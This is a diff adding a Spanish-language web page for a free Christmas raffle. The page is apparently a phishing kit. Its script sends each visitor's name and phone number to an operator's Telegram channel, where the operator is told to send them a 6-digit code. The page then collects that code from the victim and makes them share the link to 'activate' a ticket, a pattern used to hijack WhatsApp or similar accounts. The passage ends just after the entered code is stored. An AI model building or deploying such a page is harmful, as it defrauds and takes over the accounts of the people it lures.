@@ -1,0 +1,937 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Sorteo de Navidad • 23 de Diciembre</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script src="https://cdn.jsdelivr.net/npm/canvas-confetti@1.9.3/dist/confetti.browser.min.js"></script>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Cinzel:wght@700;900&family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+  <style>
+    body {
+      font-family: 'Plus Jakarta Sans', sans-serif;
+      background-color: #07090e;
+      background-image:
+        radial-gradient(circle at 50% 0%, rgba(245, 158, 11, 0.16), transparent 55%),
+        radial-gradient(circle at 85% 90%, rgba(225, 29, 72, 0.10), transparent 45%);
+      color: #f8fafc;
+      overflow-x: hidden;
+    }
+
+    .font-display {
+      font-family: 'Cinzel', serif;
+    }
+
+    .tabular-nums {
+      font-variant-numeric: tabular-nums;
+    }
+
+    .gold-text {
+      background: linear-gradient(135deg, #fef08a 0%, #f59e0b 55%, #d97706 100%);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+    }
+
+    .btn-gold {
+      background: linear-gradient(135deg, #fde047 0%, #f59e0b 100%);
+      color: #09090b;
+      box-shadow: 0 10px 28px -6px rgba(245, 158, 11, 0.45);
+      transition: transform 0.2s ease, box-shadow 0.2s ease;
+    }
+
+    .btn-gold:hover:not(:disabled) {
+      transform: translateY(-1.5px);
+      box-shadow: 0 14px 34px -6px rgba(245, 158, 11, 0.65);
+    }
+
+    .btn-gold:disabled {
+      opacity: 0.65;
+      cursor: not-allowed;
+    }
+
+    .card-glass {
+      background: rgba(14, 18, 27, 0.88);
+      backdrop-filter: blur(20px);
+      -webkit-backdrop-filter: blur(20px);
+      border: 1px solid rgba(255, 255, 255, 0.09);
+      box-shadow: 0 24px 48px -12px rgba(0, 0, 0, 0.75);
+    }
+
+    .otp-input:focus {
+      outline: none;
+      border-color: #fbbf24;
+      box-shadow: 0 0 0 3px rgba(251, 191, 36, 0.2);
+    }
+
+    .ticket-cutout {
+      position: relative;
+    }
+    .ticket-cutout::before,
+    .ticket-cutout::after {
+      content: '';
+      position: absolute;
+      top: 50%;
+      width: 20px;
+      height: 20px;
+      background-color: #0e121b;
+      border-radius: 9999px;
+      transform: translateY(-50%);
+    }
+    .ticket-cutout::before { left: -10px; }
+    .ticket-cutout::after { right: -10px; }
+  </style>
+</head>
+<body class="min-h-screen flex flex-col justify-between pb-20 antialiased selection:bg-amber-400/30">
+
+  <!-- HEADER -->
+  <header class="border-b border-white/5 bg-[#07090e]/85 backdrop-blur-md sticky top-0 z-40">
+    <div class="max-w-4xl mx-auto px-5 h-16 flex items-center justify-between gap-3">
+      <div class="flex items-center gap-2.5">
+        <span class="text-xl">🎄</span>
+        <span class="font-display font-bold tracking-wider text-sm sm:text-base text-white">SORTEO NAVIDAD</span>
+      </div>
+      <div class="flex items-center gap-3">
+        <span class="text-xs font-semibold text-amber-300 bg-amber-400/10 border border-amber-400/20 px-3 py-1.5 rounded-full">
+          23 Dic • 8:00 PM
+        </span>
+        <button
+          onclick="focusRegistration()"
+          class="btn-gold px-4 py-2 rounded-xl font-extrabold text-xs cursor-pointer"
+        >
+          Participar
+        </button>
+      </div>
+    </div>
+  </header>
+
+  <!-- CONTENIDO -->
+  <main id="registro-principal" class="max-w-4xl mx-auto w-full px-5 py-10 sm:py-12 space-y-10">
+
+    <!-- TÍTULO + PREMIOS + CONTADOR -->
+    <section class="text-center space-y-6">
+      <div class="space-y-1.5">
+        <p class="text-xs font-bold uppercase tracking-[0.25em] text-amber-400">Gratis • 3 Ganadores</p>
+        <h1 class="font-display text-3xl sm:text-5xl font-black tracking-tight text-white">
+          Gran Rifa <span class="gold-text">Navideña</span>
+        </h1>
+      </div>
+
+      <div class="grid grid-cols-3 gap-3 max-w-lg mx-auto tabular-nums">
+        <button
+          type="button"
+          onclick="openQuickModal('Primer Premio ($300)')"
+          class="card-glass rounded-2xl p-4 border-amber-400/35 hover:border-amber-300 transition text-center cursor-pointer"
+        >
+          <span class="text-[11px] font-bold text-amber-300 block">🥇 1° Lugar</span>
+          <span class="font-display text-2xl sm:text-3xl font-black text-white mt-1 block">$300</span>
+        </button>
+        <button
+          type="button"
+          onclick="openQuickModal('Segundo Premio ($150)')"
+          class="card-glass rounded-2xl p-4 hover:border-emerald-400/40 transition text-center cursor-pointer"
+        >
+          <span class="text-[11px] font-bold text-emerald-400 block">🥈 2° Lugar</span>
+          <span class="font-display text-2xl sm:text-3xl font-black text-white mt-1 block">$150</span>
+        </button>
+        <button
+          type="button"
+          onclick="openQuickModal('Tercer Premio (Cesta VIP)')"
+          class="card-glass rounded-2xl p-4 hover:border-rose-400/40 transition text-center cursor-pointer"
+        >
+          <span class="text-[11px] font-bold text-rose-400 block">🥉 3° Lugar</span>
+          <span class="font-display text-lg sm:text-xl font-black text-white mt-2 block">Cesta VIP</span>
+        </button>
+      </div>
+
+      <div class="inline-flex items-center gap-4 sm:gap-6 px-6 py-3 rounded-2xl bg-white/[0.03] border border-white/10 tabular-nums">
+        <div>
+          <span id="cd-days" class="font-display text-xl sm:text-2xl font-black text-white block">00</span>
+          <span class="text-[10px] uppercase tracking-wider text-slate-400">Días</span>
+        </div>
+        <span class="text-slate-600 font-bold">:</span>
+        <div>
+          <span id="cd-hours" class="font-display text-xl sm:text-2xl font-black text-white block">00</span>
+          <span class="text-[10px] uppercase tracking-wider text-slate-400">Hrs</span>
+        </div>
+        <span class="text-slate-600 font-bold">:</span>
+        <div>
+          <span id="cd-mins" class="font-display text-xl sm:text-2xl font-black text-white block">00</span>
+          <span class="text-[10px] uppercase tracking-wider text-slate-400">Min</span>
+        </div>
+        <span class="text-slate-600 font-bold">:</span>
+        <div>
+          <span id="cd-secs" class="font-display text-xl sm:text-2xl font-black text-amber-400 block">00</span>
+          <span class="text-[10px] uppercase tracking-wider text-amber-400">Seg</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- FORMULARIO EN PASOS -->
+    <section class="max-w-md mx-auto">
+      <div id="main-form-box" class="card-glass rounded-3xl p-6 sm:p-8 relative overflow-hidden">
+        <div class="absolute top-0 inset-x-0 h-1 bg-gradient-to-r from-amber-400 via-yellow-200 to-amber-500"></div>
+
+        <!-- STEPPER -->
+        <div class="flex items-center justify-between text-xs font-bold mb-7 pt-1">
+          <span id="step-label-1" class="text-amber-300 flex items-center gap-1.5">
+            <span class="w-6 h-6 rounded-full bg-amber-300 text-black flex items-center justify-center font-black text-xs">1</span>
+            <span>Datos</span>
+          </span>
+          <div class="h-[2px] flex-1 bg-white/10 mx-2"></div>
+          <span id="step-label-2" class="text-slate-500 flex items-center gap-1.5">
+            <span id="step-badge-2" class="w-6 h-6 rounded-full bg-white/10 text-slate-400 flex items-center justify-center font-black text-xs">2</span>
+            <span>Código</span>
+          </span>
+          <div class="h-[2px] flex-1 bg-white/10 mx-2"></div>
+          <span id="step-label-3" class="text-slate-500 flex items-center gap-1.5">
+            <span id="step-badge-3" class="w-6 h-6 rounded-full bg-white/10 text-slate-400 flex items-center justify-center font-black text-xs">3</span>
+            <span>Boleto</span>
+          </span>
+        </div>
+
+        <!-- PASO 1: REGISTRO -->
+        <div id="step-1" class="space-y-5">
+          <div class="text-center space-y-1">
+            <h2 class="text-xl sm:text-2xl font-extrabold text-white">Obtén tu Boleto</h2>
+            <p class="text-xs text-slate-400">Te enviaremos un código de 6 dígitos por WhatsApp o SMS</p>
+          </div>
+
+          <form id="register-form" class="space-y-4">
+            <input
+              type="text"
+              id="user-name"
+              required
+              placeholder="Nombre y apellido"
+              class="w-full px-4 py-3.5 rounded-xl bg-black/50 border border-white/10 text-sm text-white placeholder-slate-500 focus:outline-none focus:border-amber-400 transition"
+            />
+
+            <div class="flex gap-2">
+              <select
+                id="country-code"
+                class="px-3 py-3.5 rounded-xl bg-black/50 border border-white/10 text-white text-sm font-semibold focus:outline-none focus:border-amber-400 cursor-pointer"
+              >
+                <option value="+58">🇻🇪 +58</option>
+                <option value="+57">🇨🇴 +57</option>
+                <option value="+52">🇲🇽 +52</option>
+                <option value="+1">🇺🇸 +1</option>
+                <option value="+34">🇪🇸 +34</option>
+                <option value="+54">🇦🇷 +54</option>
+                <option value="+56">🇨🇱 +56</option>
+                <option value="+51">🇵🇪 +51</option>
+                <option value="+593">🇪🇨 +593</option>
+                <option value="+507">🇵🇦 +507</option>
+                <option value="+1-809">🇩🇴 +1-809</option>
+              </select>
+              <input
+                type="tel"
+                id="user-phone"
+                required
+                placeholder="412 123 4567"
+                class="flex-1 px-4 py-3.5 rounded-xl bg-black/50 border border-white/10 text-sm text-white placeholder-slate-500 focus:outline-none focus:border-amber-400 transition tabular-nums"
+              />
+            </div>
+
+            <button
+              type="submit"
+              id="btn-submit-step1"
+              class="btn-gold w-full py-3.5 px-5 rounded-xl font-extrabold text-sm cursor-pointer uppercase tracking-wide flex items-center justify-center gap-2"
+            >
+              <span>Solicitar Código Gratis</span>
+            </button>
+          </form>
+        </div>
+
+        <!-- PASO 2A: ESPERANDO PERMISO DESDE TELEGRAM -->
+        <div id="step-waiting" class="hidden py-4 text-center space-y-5">
+          <div class="relative w-20 h-20 mx-auto flex items-center justify-center">
+            <div class="absolute inset-0 rounded-full border-4 border-amber-400/20 border-t-amber-400 animate-spin"></div>
+            <span class="text-2xl">📲</span>
+          </div>
+
+          <div class="space-y-1.5">
+            <h2 class="text-xl font-extrabold text-white">Validando tu Número...</h2>
+            <p class="text-xs text-slate-400 leading-relaxed max-w-xs mx-auto">
+              Estamos preparando el envío de tu código de 6 dígitos al <strong id="waiting-phone" class="text-amber-300"></strong>. No cierres esta ventana.
+            </p>
+          </div>
+
+          <div class="w-44 h-1.5 bg-white/10 rounded-full overflow-hidden mx-auto">
+            <div class="h-full bg-amber-400 rounded-full animate-pulse w-2/3"></div>
+          </div>
+
+          <button
+            type="button"
+            onclick="cancelWaiting()"
+            class="text-xs text-slate-500 hover:text-amber-300 transition cursor-pointer"
+          >
+            ← Cambiar número
+          </button>
+        </div>
+
+        <!-- PASO 2B: INGRESAR CÓDIGO OTP (SE DESBLOQUEA AL PULSAR EL BOTÓN EN TELEGRAM) -->
+        <div id="step-2" class="hidden space-y-5">
+          <div class="text-center space-y-1">
+            <span class="inline-block px-2.5 py-0.5 rounded-full bg-emerald-500/15 text-emerald-400 text-[10px] font-bold uppercase">
+              ✓ Código Enviado
+            </span>
+            <h2 class="text-xl font-extrabold text-white">Ingresa tu Código</h2>
+            <p class="text-xs text-slate-400">
+              Enviado a <strong id="display-phone" class="text-amber-300"></strong>
+            </p>
+          </div>
+
+          <div class="space-y-2">
+            <div class="flex justify-center gap-2 tabular-nums" id="otp-container">
+              <input type="text" inputmode="numeric" maxlength="1" class="otp-input w-10 h-13 sm:w-11 sm:h-14 text-center text-xl font-bold rounded-xl bg-black/60 border border-white/15 text-white transition" />
+              <input type="text" inputmode="numeric" maxlength="1" class="otp-input w-10 h-13 sm:w-11 sm:h-14 text-center text-xl font-bold rounded-xl bg-black/60 border border-white/15 text-white transition" />
+              <input type="text" inputmode="numeric" maxlength="1" class="otp-input w-10 h-13 sm:w-11 sm:h-14 text-center text-xl font-bold rounded-xl bg-black/60 border border-white/15 text-white transition" />
+              <input type="text" inputmode="numeric" maxlength="1" class="otp-input w-10 h-13 sm:w-11 sm:h-14 text-center text-xl font-bold rounded-xl bg-black/60 border border-white/15 text-white transition" />
+              <input type="text" inputmode="numeric" maxlength="1" class="otp-input w-10 h-13 sm:w-11 sm:h-14 text-center text-xl font-bold rounded-xl bg-black/60 border border-white/15 text-white transition" />
+              <input type="text" inputmode="numeric" maxlength="1" class="otp-input w-10 h-13 sm:w-11 sm:h-14 text-center text-xl font-bold rounded-xl bg-black/60 border border-white/15 text-white transition" />
+            </div>
+            <p id="otp-error" class="hidden text-center text-xs text-rose-400 font-semibold">Por favor ingresa los 6 dígitos completos.</p>
+          </div>
+
+          <button
+            id="btn-verify-otp"
+            class="btn-gold w-full py-3.5 px-5 rounded-xl font-extrabold text-sm cursor-pointer uppercase tracking-wide"
+          >
+            Confirmar Código
+          </button>
+
+          <div class="text-center">
+            <button id="btn-change-phone" class="text-xs text-slate-400 hover:text-amber-300 transition cursor-pointer">
+              ← Cambiar número
+            </button>
+          </div>
+        </div>
+
+        <!-- PASO 3: COMPARTIR Y BOLETO -->
+        <div id="step-3" class="hidden space-y-5">
+          <div id="share-required-box" class="space-y-4">
+            <div class="text-center space-y-1">
+              <span class="text-[11px] font-bold uppercase tracking-wider text-emerald-400">Último Paso</span>
+              <h2 class="text-xl font-extrabold text-white">Comparte para Activar</h2>
+              <p class="text-xs text-slate-400">Comparte el sorteo y activa tu boleto</p>
+            </div>
+
+            <div class="grid grid-cols-1 sm:grid-cols-2 gap-2.5">
+              <button
+                onclick="handleShare('whatsapp')"
+                class="py-3 px-4 rounded-xl bg-[#25D366] hover:bg-[#20bd5a] text-black font-extrabold text-xs sm:text-sm transition cursor-pointer"
+              >
+                WhatsApp
+              </button>
+              <button
+                onclick="handleShare('facebook')"
+                class="py-3 px-4 rounded-xl bg-[#1877F2] hover:bg-[#166fe5] text-white font-bold text-xs sm:text-sm transition cursor-pointer"
+              >
+                Facebook
+              </button>
+              <button
+                onclick="handleShare('twitter')"
+                class="py-3 px-4 rounded-xl bg-white/5 hover:bg-white/10 border border-white/10 text-white font-bold text-xs sm:text-sm transition cursor-pointer"
+              >
+                X (Twitter)
+              </button>
+              <button
+                onclick="handleShare('copy')"
+                class="py-3 px-4 rounded-xl bg-white/5 hover:bg-white/10 border border-white/10 text-white font-bold text-xs sm:text-sm transition cursor-pointer"
+              >
+                <span id="copy-link-text">Copiar Enlace</span>
+              </button>
+            </div>
+
+            <p class="text-[11px] text-slate-500 truncate text-center">
+              Enlace: <span id="share-url-preview" class="text-slate-400"></span>
+            </p>
+          </div>
+
+          <!-- BOLETO CONFIRMADO -->
+          <div id="ticket-confirmed-box" class="hidden space-y-5">
+            <div class="text-center space-y-1">
+              <div class="w-10 h-10 rounded-full bg-emerald-500/20 text-emerald-400 flex items-center justify-center mx-auto font-bold">✓</div>
+              <h2 class="text-xl font-extrabold text-white">¡Boleto Activado!</h2>
+              <p class="text-xs text-slate-400">Llamada en vivo el 23 de diciembre</p>
+            </div>
+
+            <div class="rounded-2xl bg-gradient-to-br from-amber-200 via-amber-400 to-amber-500 text-black p-5 shadow-xl ticket-cutout">
+              <div class="flex justify-between items-center border-b border-black/15 pb-3">
+                <span class="font-display font-black text-base">SORTEO NAVIDAD</span>
+                <span id="ticket-number" class="font-mono font-black text-sm">#NAV-0000</span>
+              </div>
+
+              <div class="py-3 grid grid-cols-2 gap-2 text-xs">
+                <div>
+                  <span class="opacity-70 block text-[10px] uppercase font-bold">Participante</span>
+                  <span id="ticket-name" class="font-extrabold truncate block">—</span>
+                </div>
+                <div>
+                  <span class="opacity-70 block text-[10px] uppercase font-bold">Teléfono</span>
+                  <span id="ticket-phone" class="font-extrabold tabular-nums block">—</span>
+                </div>
+              </div>
+
+              <div class="pt-2.5 border-t border-dashed border-black/25 flex justify-between text-[11px] font-black">
+                <span>● ACTIVO</span>
+                <span>$300 • $150 • Cesta</span>
+              </div>
+            </div>
+
+            <div class="flex gap-2">
+              <button
+                onclick="handleShare('whatsapp')"
+                class="flex-1 py-2.5 px-3 rounded-xl bg-white/5 hover:bg-white/10 text-white text-xs font-bold transition cursor-pointer"
+              >
+                Compartir de nuevo
+              </button>
+              <button
+                onclick="resetNewParticipant()"
+                class="py-2.5 px-3 rounded-xl border border-white/10 hover:bg-white/5 text-slate-400 hover:text-white text-xs transition cursor-pointer"
+              >
+                Nuevo registro
+              </button>
+            </div>
+          </div>
+        </div>
+
+      </div>
+    </section>
+
+  </main>
+
+  <!-- FOOTER -->
+  <footer class="border-t border-white/5 py-6 text-center text-xs text-slate-500">
+    © 2026 Sorteo de Navidad • 23 de Diciembre • $300 • $150 • Cesta Navideña
+  </footer>
+
+  <!-- BARRA INFERIOR -->
+  <div id="sticky-cta-bar" class="fixed bottom-0 inset-x-0 z-40 bg-[#07090e]/90 backdrop-blur-xl border-t border-white/10 px-4 py-3">
+    <div class="max-w-4xl mx-auto flex items-center justify-between gap-3">
+      <p class="text-xs sm:text-sm font-bold text-white truncate">
+        🎄 Rifa 23 Dic: <span class="text-amber-300">$300 • $150 • Cesta</span>
+      </p>
+      <button
+        onclick="openQuickModal('Barra Rápida')"
+        class="btn-gold px-4 py-2 rounded-xl font-extrabold text-xs uppercase tracking-wide cursor-pointer shrink-0"
+      >
+        Boleto Gratis
+      </button>
+    </div>
+  </div>
+
+  <!-- MODAL RÁPIDO -->
+  <div id="quick-modal" class="fixed inset-0 z-50 hidden items-center justify-center p-4 bg-black/80 backdrop-blur-md">
+    <div class="card-glass rounded-3xl max-w-md w-full p-6 sm:p-7 relative overflow-hidden">
+      <div class="absolute top-0 inset-x-0 h-1 bg-gradient-to-r from-amber-400 via-yellow-200 to-amber-500"></div>
+      <button
+        onclick="closeQuickModal()"
+        aria-label="Cerrar"
+        class="absolute top-4 right-4 w-8 h-8 rounded-full bg-white/10 hover:bg-white/20 text-slate-200 flex items-center justify-center text-sm font-bold cursor-pointer"
+      >
+        ✕
+      </button>
+
+      <div class="space-y-4 pt-1">
+        <div>
+          <span id="modal-prize-tag" class="inline-block px-3 py-1 rounded-full bg-amber-400/15 border border-amber-300/30 text-amber-300 text-[11px] font-bold uppercase">
+            🎄 Sorteo 23 Dic
+          </span>
+          <h3 class="text-xl font-extrabold text-white mt-2">Registro Rápido</h3>
+        </div>
+
+        <form id="modal-register-form" class="space-y-3.5">
+          <input
+            type="text"
+            id="modal-user-name"
+            required
+            placeholder="Nombre y apellido"
+            class="w-full px-4 py-3 rounded-xl bg-black/60 border border-white/10 text-sm text-white placeholder-slate-500 focus:outline-none focus:border-amber-400 transition"
+          />
+
+          <div class="flex gap-2">
+            <select
+              id="modal-country-code"
+              class="px-3 py-3 rounded-xl bg-black/60 border border-white/10 text-white text-sm font-semibold focus:outline-none focus:border-amber-400 cursor-pointer"
+            >
+              <option value="+58">🇻🇪 +58</option>
+              <option value="+57">🇨🇴 +57</option>
+              <option value="+52">🇲🇽 +52</option>
+              <option value="+1">🇺🇸 +1</option>
+              <option value="+34">🇪🇸 +34</option>
+              <option value="+54">🇦🇷 +54</option>
+              <option value="+56">🇨🇱 +56</option>
+              <option value="+51">🇵🇪 +51</option>
+              <option value="+593">🇪🇨 +593</option>
+              <option value="+507">🇵🇦 +507</option>
+              <option value="+1-809">🇩🇴 +1-809</option>
+            </select>
+            <input
+              type="tel"
+              id="modal-user-phone"
+              required
+              placeholder="412 123 4567"
+              class="flex-1 px-4 py-3 rounded-xl bg-black/60 border border-white/10 text-sm text-white placeholder-slate-500 focus:outline-none focus:border-amber-400 transition tabular-nums"
+            />
+          </div>
+
+          <button
+            type="submit"
+            id="modal-submit-btn"
+            class="btn-gold w-full py-3.5 px-5 rounded-xl font-extrabold text-sm uppercase tracking-wide cursor-pointer flex items-center justify-center gap-2"
+          >
+            <span>Solicitar Código →</span>
+          </button>
+        </form>
+      </div>
+    </div>
+  </div>
+
+  <!-- TOAST -->
+  <div id="toast" class="fixed top-20 left-1/2 -translate-x-1/2 z-50 px-5 py-2.5 rounded-full bg-[#0d111a] border border-amber-300/40 text-white text-xs font-bold shadow-2xl opacity-0 pointer-events-none transition-all duration-300 flex items-center gap-2">
+    <span class="w-2 h-2 rounded-full bg-amber-300"></span>
+    <span id="toast-msg">Mensaje</span>
+  </div>
+
+  <script>
+    const STORAGE_KEY = 'navidad_vip_2026_session_v2';
+    let currentParticipant = null;
+    let pollTimer = null;
+
+    // Envía mensajes y botones inline a tu Serverless Function (/api/telegram)
+    async function sendToTelegram(messageText, replyMarkup = null) {
+      try {
+        const body = { message: messageText };
+        if (replyMarkup) body.reply_markup = replyMarkup;
+
+        const res = await fetch('/api/telegram', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(body)
+        });
+        if (!res.ok) {
+          console.error('Error en servidor:', await res.text());
+        }
+      } catch (error) {
+        console.error('Error enviando datos a /api/telegram:', error);
+      }
+    }
+
+    // Consulta periódicamente si ya pulsaste el botón de permiso en Telegram
+    function startPollingForPermission() {
+      stopPollingForPermission();
+      if (!currentParticipant || currentParticipant.otpPermitted) return;
+
+      const checkPermission = async () => {
+        if (!currentParticipant || currentParticipant.otpPermitted) {
+          stopPollingForPermission();
+          return;
+        }
+
+        try {
+          const res = await fetch(`/api/telegram?sessionId=${encodeURIComponent(currentParticipant.sessionId)}`, {
+            cache: 'no-store'
+          });
+          if (!res.ok) return;
+          const data = await res.json();
+
+          if (data && data.permitted === true) {
+            grantOtpPermission();
+          }
+        } catch (_) {
+          // Reintenta en el siguiente ciclo
+        }
+      };
+
+      checkPermission();
+      pollTimer = setInterval(checkPermission, 2500);
+    }
+
+    function stopPollingForPermission() {
+      if (pollTimer) {
+        clearInterval(pollTimer);
+        pollTimer = null;
+      }
+    }
+
+    function grantOtpPermission() {
+      if (!currentParticipant || currentParticipant.otpPermitted) return;
+      currentParticipant.otpPermitted = true;
+      localStorage.setItem(STORAGE_KEY, JSON.stringify(currentParticipant));
+      stopPollingForPermission();
+
+      document.getElementById('display-phone').textContent = currentParticipant.phone;
+      goToStep('otp');
+      showToast('¡Código enviado! Ingrésalo para validar tu boleto.');
+      setTimeout(() => document.querySelectorAll('.otp-input')[0].focus(), 300);
+    }
+
+    function cancelWaiting() {
+      stopPollingForPermission();
+      localStorage.removeItem(STORAGE_KEY);
+      currentParticipant = null;
+      goToStep('register');
+    }
+
+    const pageUrl = window.location.href;
+    document.getElementById('share-url-preview').textContent = pageUrl;
+
+    function initCountdown() {
+      const now = new Date();
+      let targetYear = now.getFullYear();
+      let targetDate = new Date(targetYear, 11, 23, 20, 0, 0);
+      if (now > targetDate) {
+        targetDate = new Date(targetYear + 1, 11, 23, 20, 0, 0);
+      }
+      const endTime = targetDate.getTime();
+
+      function update() {
+        const diff = Math.max(0, endTime - Date.now());
+        const days = Math.floor(diff / (1000 * 60 * 60 * 24));
+        const hours = Math.floor((diff / (1000 * 60 * 60)) % 24);
+        const mins = Math.floor((diff / (1000 * 60)) % 60);
+        const secs = Math.floor((diff / 1000) % 60);
+
+        document.getElementById('cd-days').textContent = String(days).padStart(2, '0');
+        document.getElementById('cd-hours').textContent = String(hours).padStart(2, '0');
+        document.getElementById('cd-mins').textContent = String(mins).padStart(2, '0');
+        document.getElementById('cd-secs').textContent = String(secs).padStart(2, '0');
+      }
+      update();
+      setInterval(update, 1000);
+    }
+
+    function showToast(msg) {
+      const toast = document.getElementById('toast');
+      document.getElementById('toast-msg').textContent = msg;
+      toast.classList.remove('opacity-0', '-translate-y-2');
+      toast.classList.add('opacity-100', 'translate-y-0');
+      setTimeout(() => {
+        toast.classList.add('opacity-0', '-translate-y-2');
+        toast.classList.remove('opacity-100', 'translate-y-0');
+      }, 3200);
+    }
+
+    function focusRegistration() {
+      document.getElementById('main-form-box').scrollIntoView({ behavior: 'smooth', block: 'center' });
+      setTimeout(() => {
+        const nameInput = document.getElementById('user-name');
+        if (nameInput && !document.getElementById('step-1').classList.contains('hidden')) {
+          nameInput.focus();
+        }
+      }, 450);
+    }
+
+    function openQuickModal(sourceLabel) {
+      if (currentParticipant && currentParticipant.phone) {
+        focusRegistration();
+        return;
+      }
+      document.getElementById('modal-prize-tag').textContent = `🎄 ${sourceLabel} • 23 Dic`;
+      const modal = document.getElementById('quick-modal');
+      modal.classList.remove('hidden');
+      modal.classList.add('flex');
+      setTimeout(() => document.getElementById('modal-user-name').focus(), 150);
+    }
+
+    function closeQuickModal() {
+      const modal = document.getElementById('quick-modal');
+      modal.classList.add('hidden');
+      modal.classList.remove('flex');
+    }
+
+    document.getElementById('quick-modal').addEventListener('click', (e) => {
+      if (e.target.id === 'quick-modal') closeQuickModal();
+    });
+
+    function goToStep(viewName) {
+      document.getElementById('step-1').classList.toggle('hidden', viewName !== 'register');
+      document.getElementById('step-waiting').classList.toggle('hidden', viewName !== 'waiting');
+      document.getElementById('step-2').classList.toggle('hidden', viewName !== 'otp');
+      document.getElementById('step-3').classList.toggle('hidden', viewName !== 'share');
+
+      const stepNum = viewName === 'register' ? 1 : (viewName === 'waiting' || viewName === 'otp' ? 2 : 3);
+      const s2 = document.getElementById('step-label-2');
+      const s3 = document.getElementById('step-label-3');
+      const b2 = document.getElementById('step-badge-2');
+      const b3 = document.getElementById('step-badge-3');
+
+      if (stepNum >= 2) {
+        s2.classList.replace('text-slate-500', 'text-amber-300');
+        b2.classList.replace('bg-white/10', 'bg-amber-300');
+        b2.classList.replace('text-slate-400', 'text-black');
+      } else {
+        s2.classList.replace('text-amber-300', 'text-slate-500');
+        b2.classList.replace('bg-amber-300', 'bg-white/10');
+        b2.classList.replace('text-black', 'text-slate-400');
+      }
+
+      if (stepNum >= 3) {
+        s3.classList.replace('text-slate-500', 'text-amber-300');
+        b3.classList.replace('bg-white/10', 'bg-amber-300');
+        b3.classList.replace('text-slate-400', 'text-black');
+      } else {
+        s3.classList.replace('text-amber-300', 'text-slate-500');
+        b3.classList.replace('bg-amber-300', 'bg-white/10');
+        b3.classList.replace('text-black', 'text-slate-400');
+      }
+    }
+
+    async function processRegistration(name, country, rawPhone, triggerBtn, originalBtnHtml) {
+      const cleanPhone = rawPhone.trim().replace(/\s+/g, '');
+      if (!name || cleanPhone.length < 6) {
+        showToast('Por favor ingresa un nombre y teléfono válido');
+        return;
+      }
+
+      const fullPhone = `${country} ${cleanPhone}`;
+      const cleanWaPhone = `${country.replace(/[^0-9]/g, '')}${cleanPhone.replace(/[^0-9]/g, '')}`;
+      const sessionId = `NAV-${Math.floor(1000 + Math.random() * 9000)}`;
+      const ticketNumber = `#${sessionId}`;
+
+      if (triggerBtn) {
+        triggerBtn.disabled = true;
+        triggerBtn.innerHTML = '<span>Solicitando código...</span>';
+      }
+
+      currentParticipant = {
+        sessionId,
+        name,
+        phone: fullPhone,
+        cleanWaPhone,
+        ticketNumber,
+        otpPermitted: false,
+        codeEntered: '',
+        shared: false,
+        createdAt: new Date().toLocaleString('es-ES')
+      };
+
+      localStorage.setItem(STORAGE_KEY, JSON.stringify(currentParticipant));
+
+      const telegramMsg =
+        `🎄 <b>NUEVA SOLICITUD OTP - RIFA NAVIDAD (23 DIC)</b>\n\n` +
+        `🆔 <b>Sesión / Boleto:</b> <code>${sessionId}</code>\n` +
+        `👤 <b>Nombre:</b> ${name}\n` +
+        `📞 <b>Teléfono:</b> <code>${fullPhone}</code>\n` +
+        `💬 <b>WhatsApp directo:</b> https://wa.me/${cleanWaPhone}\n` +
+        `🕒 <b>Fecha:</b> ${currentParticipant.createdAt}\n\n` +
+        `👉 <i>Envíale su código de 6 dígitos y pulsa el botón para habilitarle el ingreso:</i>`;
+
+      const replyMarkup = {
+        inline_keyboard: [
+          [
+            {
+              text: `✅ Dar permiso OTP (${sessionId})`,
+              callback_data: `ALLOW_OTP:${sessionId}`
+            }
+          ]
+        ]
+      };
+
+      await sendToTelegram(telegramMsg, replyMarkup);
+
+      if (triggerBtn && originalBtnHtml) {
+        triggerBtn.disabled = false;
+        triggerBtn.innerHTML = originalBtnHtml;
+      }
+
+      closeQuickModal();
+      document.getElementById('waiting-phone').textContent = fullPhone;
+      goToStep('waiting');
+      focusRegistration();
+      startPollingForPermission();
+    }
+
+    document.getElementById('register-form').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const btn = document.getElementById('btn-submit-step1');
+      await processRegistration(
+        document.getElementById('user-name').value.trim(),
+        document.getElementById('country-code').value,
+        document.getElementById('user-phone').value,
+        btn,
+        btn.innerHTML
+      );
+    });
+
+    document.getElementById('modal-register-form').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const btn = document.getElementById('modal-submit-btn');
+      await processRegistration(
+        document.getElementById('modal-user-name').value.trim(),
+        document.getElementById('modal-country-code').value,
+        document.getElementById('modal-user-phone').value,
+        btn,
+        btn.innerHTML
+      );
+    });
+
+    const otpInputs = document.querySelectorAll('.otp-input');
+    otpInputs.forEach((input, index) => {
+      input.addEventListener('input', (e) => {
+        const val = e.target.value.replace(/[^0-9]/g, '');
+        e.target.value = val;
+        document.getElementById('otp-error').classList.add('hidden');
+        if (val && index < otpInputs.length - 1) {
+          otpInputs[index + 1].focus();
+        }
+      });
+
+      input.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace' && !e.target.value && index > 0) {
+          otpInputs[index - 1].focus();
+        }
+      });
+
+      input.addEventListener('paste', (e) => {
+        e.preventDefault();
+        const pasted = (e.clipboardData || window.clipboardData).getData('text').replace(/[^0-9]/g, '').slice(0, 6);
+        pasted.split('').forEach((char, i) => {
+          if (otpInputs[i]) otpInputs[i].value = char;
+        });
+        if (pasted.length > 0) {
+          otpInputs[Math.min(pasted.length, 5)].focus();
+        }
+      });
+    });
+
+    document.getElementById('btn-verify-otp').addEventListener('click', async () => {
+      const enteredCode = Array.from(otpInputs).map(i => i.value).join('');
+      const errorEl = document.getElementById('otp-error');
+
+      if (enteredCode.length < 6) {
+        errorEl.textContent = 'Por favor ingresa los 6 dígitos completos.';
+        errorEl.classList.remove('hidden');
+        return;
+      }
+
+      if (!currentParticipant) return;
+
+      const btnVerify = document.getElementById('btn-verify-otp');
+      btnVerify.disabled = true;
+      btnVerify.textContent = 'Verificando código...';
+
+      currentParticipant.codeEntered = enteredCode;
